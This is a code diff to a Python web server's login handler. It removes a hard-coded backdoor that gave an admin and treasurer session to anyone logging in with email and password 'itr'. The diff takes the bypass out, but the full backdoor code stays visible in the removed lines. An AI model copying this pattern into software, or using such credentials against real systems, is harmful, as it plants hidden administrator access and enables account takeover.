@@ -1427,10 +1427,6 @@ class LocalRequestHandler(BaseHTTPRequestHandler):
                     data = self.read_body()
                     if not isinstance(data, dict):
                         raise AccountError('Invalid account request.')
-                    if path.endswith('login') and hmac.compare_digest(data.get('email', ''), 'itr') and hmac.compare_digest(data.get('password', ''), 'itr'):
-                        now = time.time(); token = secrets.token_urlsafe(32)
-                        self.server.sessions[token] = dict(expires=now + 8*3600, role='admin', username='ITR Officer')
-                        return self.json_response(200, dict(member=False, admin=True, treasurer=True, role='admin', username='ITR Officer'), self.session_cookie(token))
                     if not self.server.accounts:
                         return self.json_response(503, {'error': 'Member accounts require DATABASE_URL to be configured.'})
                     if path.endswith('signup'):
